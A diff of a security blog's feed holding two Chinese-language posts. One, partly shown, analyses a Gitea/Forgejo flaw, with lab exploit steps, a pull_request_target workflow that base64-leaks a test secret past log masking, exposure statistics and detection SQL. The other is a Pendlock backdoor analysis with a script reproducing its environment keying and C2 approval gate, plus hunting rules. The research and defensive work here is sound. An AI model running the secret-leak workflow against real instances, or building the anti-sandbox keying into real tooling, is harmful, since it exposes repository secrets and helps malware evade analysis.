-<li><code>services/pull/pull.go:58</code>  的  <code>NewPullRequest</code>  没有  <code>IsBranchExist</code>  校验； <code>services/pull/merge_tree.go:103</code>  随后直接  <code>GetRefCommitID(ctx, git.BranchPrefix+pr.BaseBranch)</code> ，又把这个 describe 串解析了一遍。</li>
-<li>真正触发 workflow 的是  <code>services/actions/notifier_helper.go:228-233</code> ：</li>
-</ul>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> input.PullRequest != <span class="literal">nil</span> &#123;</span><br><span class="line">    <span class="comment">// detect pull_request_target workflows</span></span><br><span class="line">    baseRef := git.BranchPrefix + input.PullRequest.BaseBranch</span><br><span class="line">    baseCommit, err := gitRepo.GetCommit(ctx, baseRef)</span><br><span class="line">    <span class="keyword">if</span> err != <span class="literal">nil</span> &#123;</span><br><span class="line">        <span class="keyword">return</span> fmt.Errorf(<span class="string">&quot;gitRepo.GetCommit: %w&quot;</span>, err)</span><br><span class="line">    &#125;</span><br><span class="line">    baseWorkflows, _, baseFiltered, _, err := actions_module.DetectWorkflows(ctx, gitRepo, baseCommit, input.Event, input.Payload, <span class="literal">false</span>)</span><br><span class="line">    ...</span><br></pre></td></tr></table></figure>
-<p>这里的  <code>baseCommit</code>  就是攻击者 PR 里某个 commit； <code>DetectWorkflows</code>  会从这个 commit 的  <code>.gitea/workflows/</code>  里读  <code>pull_request_target</code>  workflow。权限侧同样没有兜底： <code>models/secret/secret.go:166-171</code>  对 fork PR 的 secret 剥离逻辑显式排除了  <code>pull_request_target</code> ； <code>services/actions/notifier_helper.go:532</code>  的  <code>ifNeedApprovalWith</code>  也直接对 target 事件返回  <code>false</code> 。fork 作者本来应该被 “首次贡献者审批” 卡住，但这条链上  <code>need_approval=0</code> 。</p>
-<h2 id="三-本机靶场2850-接-runner-实跑29-dev-没有"><a class="anchor" href="#三-本机靶场2850-接-runner-实跑29-dev-没有">#</a> 三、本机靶场：28.5.0 接 runner 实跑，29-dev 没有</h2>
-<p>我们在本机用官方二进制起了两个 Gitea 实例：28.5.0（2026-12-17 发布，端口 18300）和 29.0.0-dev（ <code>7a749e8521</code> ，端口 18301），都用 SQLite。第一轮先确认 “能不能建出 describe base 的 PR、会不会生成 target run”，第二轮在 28.5.0 上接 runner 把 secret 真正带出来。</p>
-<p>第一轮的步骤不复杂：</p>
-<ol>
-<li>建 owner（admin）和 attacker 两个用户；owner 建仓库  <code>victim</code> ，默认分支  <code>main</code> ，开启 Actions。</li>
-<li>attacker fork 仓库，在 fork 里建分支  <code>pr1</code> ，提交  <code>.gitea/workflows/leak.yml</code> （ <code>on: pull_request_target</code> ，step 里打印  <code>secrets.FLAG</code> ），push。</li>
-<li>attacker 用  <code>pr1</code>  向  <code>main</code>  建普通 PR #1，让 base 仓库生成  <code>refs/pull/1/head</code> 。28.5.0 上这个 ref 指向  <code>1b7bbf31df9948288b741991cac7acd656da6063</code> 。</li>
-<li>fork 再建  <code>pr2</code>  分支（多一个  <code>x.txt</code>  提交），然后向  <code>main-1-g1b7bbf31df9948288b741991cac7acd656da6063</code>  建 PR #2。</li>
-</ol>
-<p>28.5.0 的结果：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">HTTP 201</span><br><span class="line">pull_request.base_branch = main-1-g1b7bbf31df9948288b741991cac7acd656da6063</span><br><span class="line">pull_request.merge_base   = 1b7bbf31df9948288b741991cac7acd656da6063</span><br></pre></td></tr></table></figure>
-<p><code>action_run</code>  表里出现了一行（当时还没接 runner，状态 waiting）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">trigger_event       = pull_request_target</span><br><span class="line">workflow_id         = leak.yml</span><br><span class="line">workflow_commit_sha = 1b7bbf31df9948288b741991cac7acd656da6063</span><br><span class="line">is_fork_pull_request= 1</span><br><span class="line">need_approval       = 0</span><br><span class="line">status              = 5 (waiting)</span><br></pre></td></tr></table></figure>
-<p><code>workflow_commit_sha</code>  指向的是 PR #1 的 head commit，不是  <code>main</code>  的 commit； <code>need_approval=0</code>  说明 fork 审批被绕过。</p>
-<p>第二轮把 runner 接上。我们注册了  <code>act_runner 0.2.3</code> ，然后在 owner 仓库里配置了一个测试 secret  <code>FLAG</code> ，值用  <code>FLAG_secret_3hao_gitea_20261225</code> 。attacker 在 fork 里新建  <code>leak2</code>  分支，把 workflow 改成输出 secret 的 base64：</p>
-<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">name:</span> <span class="string">leak</span></span><br><span class="line"><span class="attr">on:</span> <span class="string">pull_request_target</span></span><br><span class="line"><span class="attr">jobs:</span></span><br><span class="line">  <span class="attr">pwn:</span></span><br><span class="line">    <span class="attr">runs-on:</span> <span class="string">ubuntu-latest</span></span><br><span class="line">    <span class="attr">steps:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">run:</span> <span class="string">|</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;B64=$(printf &#x27;%s&#x27; &#x27;$<span class="template-variable">&#123;&#123; secrets.FLAG &#125;&#125;</span>&#x27; | base64 -w0)&quot;</span></span><br></pre></td></tr></table></figure>
-<p><code>leak2</code>  的 commit 是  <code>8cdbeaa12ba144085a0d63429b268311b7ba9f46</code> 。attacker 先用  <code>leak2</code>  向  <code>main</code>  建普通 PR #3，让 base 仓库生成  <code>refs/pull/3/head</code> ；再建  <code>pr4</code>  分支，向  <code>main-1-g8cdbeaa12ba144085a0d63429b268311b7ba9f46</code>  建 PR #4。PR #4 返回 201，数据库里的 base 和 merge_base 都落在  <code>8cdbeaa...</code>  上， <code>action_run</code>  表里出现第 2 行：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">trigger_event        = pull_request_target</span><br><span class="line">workflow_id          = leak.yml</span><br><span class="line">workflow_commit_sha  = 8cdbeaa12ba144085a0d63429b268311b7ba9f46</span><br><span class="line">ref                  = refs/pull/4/head</span><br><span class="line">is_fork_pull_request = 1</span><br><span class="line">need_approval        = 0</span><br><span class="line">status               = 1 (success)</span><br></pre></td></tr></table></figure>
-<p>runner 日志里，明文  <code>secrets.FLAG</code>  被自动打码成  <code>***</code> ，但 base64 后的字符串没有被拦：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">B64=RkxBR19zZWNyZXRfM2hhb19naXRlYV8yMDI2MTIyNQ==</span><br><span class="line"># 解码 = FLAG_secret_3hao_gitea_20261225</span><br></pre></td></tr></table></figure>
-<div class="note warning">
-<p>这里的  <code>FLAG</code>  是靶场自己配置的测试 secret，不是任何真实凭据。输出 base64 只是为了绕开 runner 日志对明文 secret 的自动打码，方便证明拿到的是完整值。</p>
-</div>
-<p>同样的 describe base 请求在 29.0.0-dev 上（第一轮的 PR #2）仍然返回 201， <code>base_branch</code>  也仍然原样存成 describe 串，但  <code>action_run</code>  表是 0 行。原因是 #40440（ <code>e1d2e94a</code> ，2026-11-21）把  <code>pull_request_target</code>  改成从 default branch 读 workflow， <code>services/actions/notifier_helper.go:265-273</code>  里多了一段  <code>defaultCommit</code>  判断。注意：29-dev 的 PR 创建校验仍然没有 Forgejo 那种  <code>ErrBaseIsNotBranch</code> ，它只是把 secrets 链在 workflow 读取处截断了。</p>
-<h3 id="为什么-29-dev-的缓解不算完整修复"><a class="anchor" href="#为什么-29-dev-的缓解不算完整修复">#</a> 为什么 29-dev 的缓解不算完整修复</h3>
-<p>#40440 只是把  <code>pull_request_target</code>  的 workflow 来源固定到 default branch，确实切断了 “从攻击者 commit 读 workflow” 这条最危险的路径；但它没有回答 “PR 的 base 为什么可以不是分支”。在我们的 29-dev 实例里，PR #2 仍然能建出来，数据库里仍然存着  <code>main-1-g...</code>  的 base，说明入口校验还是缺的。对只跑  <code>pull_request</code> （非 target）的仓库，或者未来某个新的触发器又从 base 取 commit，这个口子仍可能被重新利用。更稳妥的做法还是把 Forgejo 补丁里的  <code>ErrBaseIsNotBranch</code>  和  <code>show-ref --verify</code>  一起 backport 过来，而不是只靠 default branch 这一层。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149539053-d2a24-gitea_28_code_path.png?v=1" alt="Gitea 28.5.0 入口与执行链" /></p>
-<h2 id="四-版本矩阵与-gogs"><a class="anchor" href="#四-版本矩阵与-gogs">#</a> 四、版本矩阵与 Gogs</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149633194-4mn7k-gitea_version_matrix.png?v=1" alt="Gitea / Gitea dev / Gogs 版本矩阵" /></p>
-<p>Gogs 这边没有 Actions 模块，也不存在  <code>pull_request_target</code> ；它的  <code>HasBranch</code> / <code>RepoHasBranch</code>  走  <code>git show-ref --verify --end-of-options refs/heads/&lt;name&gt;</code> ，精确匹配 ref，不解析 revision 表达式；建 PR 前  <code>comparePull</code>  先  <code>if !baseGitRepo.HasBranch(ctx, base) return 404</code> 。所以 Gogs 0.14.4 和 main 都不在这条链上。</p>
-<h2 id="五-公网暴露面79-台可达-forgejo-里-671-仍在受影响版本"><a class="anchor" href="#五-公网暴露面79-台可达-forgejo-里-671-仍在受影响版本">#</a> 五、公网暴露面：79 台可达 Forgejo 里 67.1% 仍在受影响版本</h2>
-<p>写稿时我们顺手做了一轮只读测绘：把公开的实例列表和搜索引擎里的 “Powered by Forgejo” / “Gitea: Git with a cup of coffee” 命中并起来，去重得到 149 个域名；每个域名只打三个只读 GET—— <code>/api/v1/version</code> 、 <code>/user/sign_up</code> 、 <code>/api/v1/repos/search?limit=30</code> ——84 台有响应（Forgejo 79，Gitea 5）。没登录、没提交任何表单、没碰业务数据。</p>
-<p><strong>版本分布（79 台 Forgejo）</strong></p>
-<ul>
-<li>受影响（15.0.x &lt; 15.0.15、16.x、17.0.0–17.0.4）：53 台，67.1%</li>
-<li>已修（17.0.5 ×20、15.0.15 ×1）：21 台，26.6%</li>
-<li>11.x 老版 2 台；dev 版 3 台</li>
-</ul>
-<p>单看版本号，17.0.5 有 20 台、17.0.4 还有 16 台 —— 补丁发了两天，停在 17.0.4 的比升上 17.0.5 的少不了几台。</p>
-<p><strong>配置特征</strong></p>
-<ul>
-<li>Actions 在用：79 台里 58 台（73.4%）；53 台受影响实例里 39 台（73.6%）</li>
-<li>开放注册：79 台里 9 台（11.4%）的  <code>/user/sign_up</code>  直接给邮箱注册表单；50 台明确关闭；20 台被 Anubis / Cloudflare 挡住看不出</li>
-<li>三样凑齐（受影响 + Actions 在用 + 开放注册）：5 台 —— 版本分别是 17.0.3、15.0.14、15.0.11、17.0.2、15.0.14</li>
-<li>另有 8 台是「受影响 + Actions 在用 + 注册状态被 Anubis/CF 挡住」；26 台是「受影响 + Actions 在用 + 注册关闭」</li>
-</ul>
-<p><strong>Gitea 那 5 台</strong>：28.3.0 一台（按本文前面的同源分析在射程内）、29.0.0-dev 一台（已缓解）、1.27.3 两台、1.15.9 一台。</p>
-<p>口径说明： <code>has_actions</code>  取的是  <code>/api/v1/repos/search</code>  最近 30 个公开仓库的仓库字段，是抽样，不是实例级开关；「开放注册」只看  <code>/user/sign_up</code>  给不给带  <code>name=&quot;email&quot;</code>  的注册表单，没区分「注册需管理员批准」。全程只读三个 GET，没登录、没提交任何表单、没碰业务数据。</p>
-<p>三样凑齐的 5 台未列名单，避免指路。</p>
-<h2 id="六-修复面与检测"><a class="anchor" href="#六-修复面与检测">#</a> 六、修复面与检测</h2>
-<p>截至 2026-12-25，Gitea 官方没有发布对应 advisory；公开的 NVD/GHSA/Corgea/ostorlab/rescana 分析也都只写了 Forgejo。我们把代码和本机实测整理在这里：28.5.0 接上  <code>act_runner</code>  后， <code>pull_request_target</code>  以  <code>need_approval=0</code>  实跑，secret 被编成 base64 从 runner 日志带出。建议 Gitea 28.5.0 用户先按临时缓解处理：关闭 Actions，或至少禁止 fork PR 触发  <code>pull_request_target</code> ；等 Gitea 把 #40440 和 PR 创建校验一起 backport 到稳定版再恢复。</p>
-<p>如果要在自己的实例里排查，可以先从 PR 的 base 名称入手：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="comment">-- Gitea 28.5.0 SQLite</span></span><br><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, base_branch, head_branch</span><br><span class="line"><span class="keyword">FROM</span> pull_request</span><br><span class="line"><span class="keyword">WHERE</span> base_branch GLOB <span class="string">&#x27;*-g[0-9a-f]*&#x27;</span>;</span><br></pre></td></tr></table></figure>
-<p>再关联  <code>action_run</code> ，看  <code>trigger_event='pull_request_target'</code>  且  <code>workflow_commit_sha</code>  不等于 base 仓库默认分支 head 的记录：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, trigger_event, workflow_id, workflow_commit_sha,</span><br><span class="line">       is_fork_pull_request, need_approval</span><br><span class="line"><span class="keyword">FROM</span> action_run</span><br><span class="line"><span class="keyword">WHERE</span> trigger_event = <span class="string">&#x27;pull_request_target&#x27;</span></span><br><span class="line">  <span class="keyword">AND</span> workflow_commit_sha <span class="keyword">NOT</span> <span class="keyword">IN</span> (</span><br><span class="line">    <span class="keyword">SELECT</span> commit_id <span class="keyword">FROM</span> branch</span><br><span class="line">    <span class="keyword">WHERE</span> <span class="keyword">name</span> = <span class="string">&#x27;main&#x27;</span> <span class="keyword">AND</span> repo_id = action_run.repo_id</span><br><span class="line">  );</span><br></pre></td></tr></table></figure>
-<p>对写检测规则的人来说，这里还有一个容易漏掉的点：不要只匹配标准的  <code>git describe</code>  输出格式。describe 串里的 tag 段可以是任意字符串，真正起作用的是末尾的  <code>-g&lt;hex&gt;</code> ；只按  <code>v1.0-1-g...</code>  这种模板去匹配，会漏掉  <code>main-1-g...</code> 、 <code>foo-1-g...</code>  这类同样能被 git 解析的变体。更稳的检测是直接看 PR 的 base 是否等于仓库里真实存在的分支名，而不是做字符串正则。</p>
-<p>最后放一张本机靶场的证据图：</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798151154263-rmjyq-gitea_lab_evidence.png?v=1" alt="Gitea 28.5.0 本机靶场证据" /></p>
-<h2 id="七-结论"><a class="anchor" href="#七-结论">#</a> 七、结论</h2>
-<ul>
-<li>Gitea 28.5.0（当前 stable）和 Forgejo 15.0.14 共享同一条 base ref →  <code>GetCommit</code>  →  <code>DetectWorkflows</code>  链， <code>IsBranchExist</code>  的  <code>cat-file</code>  判断会被 describe 形态的 revision 表达式骗过。</li>
-<li>本机 28.5.0 实测：describe base 的 PR #4 返回 201， <code>merge_base</code>  指向 PR #3 的 head commit； <code>action_run</code>  #2 以  <code>need_approval=0</code>  实跑成功，runner 日志里的 base64 解码得到靶场  <code>FLAG</code> 。29.0.0-dev 由 #40440 改成 default branch 读取后  <code>action_run=0</code> ，但 PR 创建校验仍缺。</li>
-<li>Gogs 无 Actions、分支校验用  <code>show-ref --verify</code> ，不受影响。</li>
-<li>Gitea 官方尚未发 advisory；建议先关闭 Actions 或限制 fork PR 的 target 事件，等稳定版修复。</li>
-</ul>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>CVE-2026-159194</tag>
-        <tag>Forgejo</tag>
-        <tag>Git</tag>
-        <tag>Gitea</tag>
       </tags>
   </entry>
   <entry>
@@ -1698,6 +1934,71 @@
       </tags>
   </entry>
   <entry>
+    <title>只对一台机器解锁：拆 Pendlock 的审批闸门与环境密钥</title>
+    <url>/2026/12/22/pendlock-approval-gate-env-keying/</url>
+    <content><![CDATA[<h2 id="一个被端侧拦了三次的投递链"><a class="anchor" href="#一个被端侧拦了三次的投递链">#</a> 一个被端侧拦了三次的投递链</h2>
+<p>Bitdefender 在 12 月公开了 Rust 后门 Pendlock 的分析：英国一家机构在 10 月 13 日 11:55 落地  <code>C:\Users\Public\kcinst32.dll</code> ，11:57 由服务拉起  <code>cmd.exe /c start C:\Users\Public\kcinst.exe</code> （SYSTEM 权限），12:21 换成第二版重试；9 天后 10 月 22 日 16:23 又换第三版，16:24 再次拉起。三次 loader 全被端侧拦下，植入体一次都没跑起来，但攻击者换版本的节奏没停。</p>
+<a id="more"></a>
+<p>这条链的每一段都能在公开报告里对上号：loader  <code>KcInst32.dll</code>  只有 18,944 字节，导出函数  <code>KcPostInstall</code>  是空的，活全在  <code>DllMain</code>  里；它读取同目录的  <code>unknown.ico</code> （154 KB 的 Donut shellcode，Chaskey-CTR 加密），解密出约 200 KB 的 Rust stager，映射进隐藏且挂起的  <code>msiexec.exe</code>  里执行。stager 自带静态链接的 mbedTLS 1.2，直接走 Winsock 发  <code>POST /api/v2/sdk/init</code> ，UA 写成  <code>WorkspaceCloud-SDK/4.2.1</code> ，C2 挂在 CloudFront 后面。植入体是 515 KB 的 Rust DLL，编译时间 2026-09-20 04:32 UTC，比 stager 晚 10 分钟，支持 40 条命令。</p>
+<p>入口怀疑是内网那台 AhsayCBS 备份服务器，对应 CVE-2026-105133 与 CVE-2026-105134，厂商热修发布于 10 月 12 日，正好在第一次投递前一天。报告也写明这只是时间窗口吻合，没有拿到实锤。</p>
+<p>真正让这套东西值得单独拆的，是它对付沙箱和哈希情报的方式：不靠免杀，靠「不给」。</p>
+<h2 id="四层关卡域-审批-主机名-重加密"><a class="anchor" href="#四层关卡域-审批-主机名-重加密">#</a> 四层关卡：域、审批、主机名、重加密</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797969979371-z1q22-pendlock-layers.png?v=2" alt="Pendlock 四层过滤示意" /></p>
+<p><strong>第一层，loader 绑域。</strong> 第三版 loader 读取本机的 AD DNS 域名，做 SHA-256 后与内置哈希比对；不匹配就静默返回，宿主进程照常运行，不报错也不崩。匹配后用「域名 + 载荷头部盐」的 SHA-256 切出 AES-128-CBC 的 key 和 IV。域名本身不写在 loader 里，所以副本拿到别处根本解不开 —— 代价是攻击者动手前就得知道目标的内部域名。</p>
+<p><strong>第二层，C2 审批闸门。</strong> stager 把主机指纹（计算机名、AD 域、PID、宿主进程名，英国版还加了 MAC）用 AES-256-GCM 加密后塞进  <code>d</code>  字段， <code>fp</code>  其实是 build ID（AES key 的 SHA-256 前 16 位 hex）。C2 的回复只有四种： <code>pending</code> （≤256 字节，睡 14.6~25.4 秒再问，实现是  <code>14600 + rand() % 10801</code>  毫秒）、 <code>denied</code> （退出）、大于 256 字节（才是加密载荷）、其他（重试，连续三次失败后重新解析域名）。沙箱跑 stager 只能拿到 endless pending 或者 denied。</p>
+<p><strong>第三层，植入体绑单机。</strong> 配置块是 1024 字节，AES-128-ECB 加密，key 拆成  <code>CONFIG_KEY_PART_0</code> ~ <code>3</code>  四个 dword 放在  <code>.text</code>  段里，解密后开头是  <code>DE C0 AD DE BE EF CA FE</code> 。偏移  <code>0x23C</code>  是 keying 模式（0 关闭、1 计算机名、2 首块网卡 MAC 小写 12 位 hex、3 DNS 域）， <code>0x240</code>  存 32 字节 SHA-256 期望值。不匹配就  <code>ExitProcess(0)</code> ，在任何规避代码和网络代码之前。v2.5.3 相比 v2.5.2，1,243 个函数里 1,240 个完全一样，只多了两个新函数和改了一处启动调用 —— 加这把锁的成本极低。</p>
+<p><strong>第四层，每次下载重加密。</strong> Bitdefender 隔半小时从活 C2 取了两次载荷，两份文件除了加密配置块和解它的 key 之外完全一致。C2 每次现生成随机 key 重封装配置，所以同主机两次下载的哈希必然不同，哈希共享情报直接失效。</p>
+<div class="note warning">
+<p>第四层不是锁。key 跟着文件一起发，谁拿到文件都能解开配置 —— 它挡的是「同一个哈希传给下一个受害者」，不是「拿到副本的人运行它」。真正让副本失效的是第一层和第三层。</p>
+</div>
+<h2 id="本地复刻把四层压进一个脚本"><a class="anchor" href="#本地复刻把四层压进一个脚本">#</a> 本地复刻：把四层压进一个脚本</h2>
+<p>公开报告把协议和字段都给全了，我照着在 Linux 上写了个 160 行的实验脚本，不联网、不碰任何真实样本，只验证每一层的判定逻辑和量化表现。核心就是三段： <code>loader_build/loader_open</code>  做域锁， <code>seal_config/implant_run</code>  做主机名锁， <code>C2.poll</code>  做闸门和重加密。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">loader_open</span>(<span class="params">blob: bytes, domain: str</span>) -&gt; bytes | <span class="keyword">None</span>:</span></span><br><span class="line">    salt, want, ct = blob[:<span class="number">16</span>], blob[<span class="number">16</span>:<span class="number">48</span>], blob[<span class="number">48</span>:]</span><br><span class="line">    <span class="keyword">if</span> sha256(domain.encode()) != want:      <span class="comment"># 不匹配就安静返回</span></span><br><span class="line">        <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line">    kh = sha256(domain.encode() + salt)</span><br><span class="line">    dec = Cipher(algorithms.AES(kh[:<span class="number">16</span>]), modes.CBC(kh[<span class="number">16</span>:<span class="number">32</span>])).decryptor()</span><br><span class="line">    pt = dec.update(ct) + dec.finalize()</span><br><span class="line">    <span class="keyword">return</span> pt[:-pt[<span class="number">-1</span>]]</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">implant_run</span>(<span class="params">pkg: dict</span>) -&gt; int:</span></span><br><span class="line">    key = bytes.fromhex(pkg[<span class="string">&quot;key&quot;</span>])</span><br><span class="line">    dec = Cipher(algorithms.AES(key), modes.ECB()).decryptor()</span><br><span class="line">    raw = dec.update(bytes.fromhex(pkg[<span class="string">&quot;cfg_ct&quot;</span>])) + dec.finalize()</span><br><span class="line">    cfg = json.loads(raw.rstrip(<span class="string">b&quot;\x00&quot;</span>))</span><br><span class="line">    mode = cfg[<span class="string">&quot;keying_mode&quot;</span>]                     <span class="comment"># 1=主机名 2=MAC 3=域</span></span><br><span class="line">    got = sha256(host_value(mode)).hex()</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> hmac.compare_digest(got, cfg[<span class="string">&quot;sealed&quot;</span>]):</span><br><span class="line">        <span class="keyword">return</span> <span class="number">3</span>                                  <span class="comment"># 对应 ExitProcess(0) 之前退出</span></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span></span><br></pre></td></tr></table></figure>
+<p>闸门部分照着报告里的时序写： <code>pending</code>  时真的睡  <code>14.6 + rand(0,10.8)</code>  秒， <code>denied</code>  直接返回，批准后每次生成新的 32 字节 AES-GCM key 重封装。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock1</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock2</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py gate</span><br></pre></td></tr></table></figure>
+<p>跑出来的结果（本机实测，原样粘贴）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[lock1] blob=640B  sha256=9b64e5081888119c</span><br><span class="line">[lock1] open in  corp.example.internal: OK</span><br><span class="line">[lock1] open in  lab.local: None (静默退出)</span><br><span class="line">[lock2] host=WS-0421 本机跑 -&gt; exit=0</span><br><span class="line">[lock2] 复制到 OTHER-PC -&gt; exit=3</span><br><span class="line">[lock2] mode2(MAC) exit=0  mode3(domain) exit=0</span><br><span class="line">[lock2] mode3 换域 wrong.local -&gt; exit=3</span><br><span class="line">[gate] sandbox init -&gt; &#123;&quot;status&quot;: &quot;pending&quot;&#125;</span><br><span class="line">[gate] sandbox poll #1 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (23.5s)</span><br><span class="line">[gate] sandbox poll #2 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (38.4s)</span><br><span class="line">[gate] approved payload1=2179B sha256=ccdbc5f9efa1a64a</span><br><span class="line">[gate] approved payload2=2179B sha256=d4ea203d278e9907</span><br><span class="line">[gate] same-hash? False</span><br><span class="line">[gate] payload1/payload2 内层配置相同? True  外层 key 不同? True</span><br><span class="line">[gate] payload1 本机跑 exit=0  payload2 本机跑 exit=0</span><br><span class="line">[gate] payload1 拷到 OTHER-PC exit=3</span><br></pre></td></tr></table></figure>
+<p>几个数字值得记一下：沙箱两次轮询实际耗了 23.5 秒和 38.4 秒（每轮随机 14.6~25.4 秒，加上脚本开销）；同主机两次下载哈希分别是  <code>ccdbc5f9…</code>  和  <code>d4ea203d…</code> ，内层配置字节完全一致，只有外层 key 换了；两份在本机都返回 0，拷到  <code>OTHER-PC</code>  都返回 3。整个实验从写到跑完不到 10 分钟，说明这套「闸门 + 环境密钥」的工程门槛并不高，麻烦的是前期情报（目标内部域名）和投递。</p>
+<h2 id="踩到的坑"><a class="anchor" href="#踩到的坑">#</a> 踩到的坑</h2>
+<ol>
+<li><strong>哈希大小写。</strong> Windows 的  <code>GetComputerNameW</code>  返回的计算机名通常是大写，我的脚本一开始拿  <code>socket.gethostname()</code>  的小写值去比对，同一台机器直接 exit=3。做样本分析时如果复算 keying 哈希对不上，先怀疑大小写和编码，再怀疑 keying 模式。</li>
+<li><strong>判载荷看长度，不看内容。</strong> 报告写得很清楚：HTTP 200 且响应 ≤256 字节，才去看里面是不是  <code>pending</code> / <code>denied</code> ；超过 256 字节直接当载荷。反过来写解析器，把 JSON 解析成功当判据，遇到畸形载荷会走错分支。</li>
+<li><strong> <code>pending</code>  的阈值和重试。</strong>  <code>14600 + rand() % 10801</code>  毫秒意味着 15~25 秒一轮，连续三次失败后丢弃缓存的 C2 地址重新解析域名。沙箱如果只等 60 秒就下结论「无外联」，会漏掉后面几轮。</li>
+<li><strong>第四层不是锁。</strong> 我在实验里专门打了  <code>内层配置相同? True</code>  这一行：同主机两份载荷都能跑，说明重加密只改变文件哈希。看到「每次哈希不同」就以为副本无法运行，是误读。</li>
+<li><strong>反射加载后的头部擦除。</strong> stager 映射 DLL 后会抹掉 PE 头，内存扫描按 MZ/PE 特征找模块会漏；报告里的猎杀建议是盯行为，不是盯内存镜像。</li>
+</ol>
+<h2 id="别追哈希追行为"><a class="anchor" href="#别追哈希追行为">#</a> 别追哈希，追行为</h2>
+<p>报告末尾那句判断很实在：攻击者能把每个副本都改掉，改不掉的是「必须先创建宿主进程、必须先连 C2」。我按这个思路写了个小脚本  <code>hunt_pendlock.py</code> ，把六条行为规则挂到 JSONL 事件流上，用 10 条合成事件（4 条正常、6 条恶意）跑了一遍：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[S1] 2026-10-13T11:57:02Z host=srv-bak01 服务安装指向 Users\Public 下的 cmd 启动</span><br><span class="line">[S6] 2026-10-13T11:57:02Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line">[S2] 2026-10-13T11:57:04Z host=srv-bak01 msiexec 以挂起且无 /i /x 参数启动（sacrificial process）</span><br><span class="line">[S4] 2026-10-13T11:57:05Z host=srv-bak01 服务器直接向 1.1.1.1 / 8.8.8.8 发 53 端口 DNS</span><br><span class="line">[S5] 2026-10-13T11:57:06Z host=srv-bak01 SDK 伪装 UA 打 /api/v2/sdk/init</span><br><span class="line">[S3] 2026-10-13T12:20:44Z host=srv-ita02 wsmprovhost 不带 -Embedding 启动</span><br><span class="line">[S6] 2026-10-13T12:21:10Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line"></span><br><span class="line">scanned=10 hits=7</span><br></pre></td></tr></table></figure>
+<p>4 条正常事件（ <code>svchost.exe -k netsvcs</code>  服务、 <code>explorer.exe</code>  启动、内网 DNS、普通浏览器 UA）零命中，6 条恶意事件命中 7 次（S1 和 S6 同时命中同一条服务安装）。规则不依赖文件哈希、域名或 UA 的完整值，换 build、换 CloudFront 域名都还在。</p>
+<div class="note info">
+<p>六条规则对应的事件源：Sysmon EID 1（进程创建，看  <code>suspended</code> 、命令行里有没有  <code>/i</code> 、 <code>-Embedding</code> ）、EID 13 注册表（服务项）、Windows System 日志 7045（服务安装，配合「10 秒内删除」的时间窗）、Sysmon EID 22（DNS 查询，看目标服务器是不是直连 1.1.1.1/8.8.8.8）、TLS 代理日志（ <code>WorkspaceCloud-SDK/4.2.1</code> 、 <code>/api/v2/sdk/init</code> ）。</p>
+</div>
+<h2 id="防守侧优先级"><a class="anchor" href="#防守侧优先级">#</a> 防守侧优先级</h2>
+<p>报告给的几条建议按投入产出排一遍：</p>
+<ol>
+<li><strong>拦「牺牲进程」行为，不拦文件。</strong> 新创建的系统进程处于挂起态、缺少常规参数（ <code>msiexec</code>  没有  <code>/i</code>  或  <code>/x</code> 、 <code>wsmprovhost</code>  没有  <code>-Embedding</code> ），随后发起外联 —— 英国版是  <code>msiexec.exe</code> ，意大利版是  <code>wsmprovhost.exe</code> 。误报点在于正常安装也会用  <code>msiexec</code> ，先把软件分发工具的行为基线跑出来。</li>
+<li><strong>短命服务 + Public 目录批处理。</strong>  <code>gethostsystem</code>  这类提权会在几秒内创建服务、执行  <code>C:\Users\Public</code>  下的  <code>.bat</code> 、再删掉服务。7045 事件里看到  <code>ImagePath</code>  指向  <code>cmd.exe</code>  加 Public 目录批处理，直接告警。</li>
+<li><strong>服务器出站 DNS 收口。</strong> stager 自己解析域名，顺序是缓存 → 直连 1.1.1.1/8.8.8.8 的 UDP 53 → DoH → 系统解析器。把服务器出站 DNS 强制走内网解析器，能把这条路径逼到可记录的日志里。</li>
+<li><strong>留内存和全流量。</strong> 所有样本共用一个静态 PSK（Bitdefender 没公开值），内层 AES-GCM 的 key 由 HKDF-SHA256 从 PSK 派生，salt 是  <code>c2-framework-psk-salt-v1</code> 、info 是  <code>c2-encryption-key</code> 。外层 TLS 能解开的话，内层理论上可以离线解 —— 这属于事后取证手段，不是控制措施。</li>
+<li><strong>备份服务器按域控的待遇打补丁和监控。</strong> 英国那条链的命令就是从备份服务器发出来的。这类机器挂着全网凭据，管理口应收进管理员网段。</li>
